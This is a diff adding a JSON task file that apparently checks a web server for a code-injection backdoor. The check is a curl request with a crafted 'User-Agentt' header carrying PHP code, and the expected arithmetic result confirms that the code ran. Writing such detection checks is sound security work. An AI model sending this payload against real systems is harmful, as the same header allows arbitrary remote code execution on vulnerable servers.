@@ -1,0 +1,13 @@
+{
+  "tasks": [
+    {
+      "id": "wait enviroment to setup",
+      "command": "sleep 10"
+    },
+    {
+      "id": "check for vulnerbility",
+      "command": "curl -i -k -X GET 'http://{ip}:80/' -H 'Host: localhost:8080' -H 'Accept-Encoding: gzip, deflate' -H 'Accept: */*' -H 'Accept-Language: en' -H 'User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/87.0.4280.88 Safari/537.36' -H 'User-Agentt: zerodiumvar_dump(233*233);' -H 'Connection: close'",
+      "expect": "int(54289)"
+    }
+  ]
+}
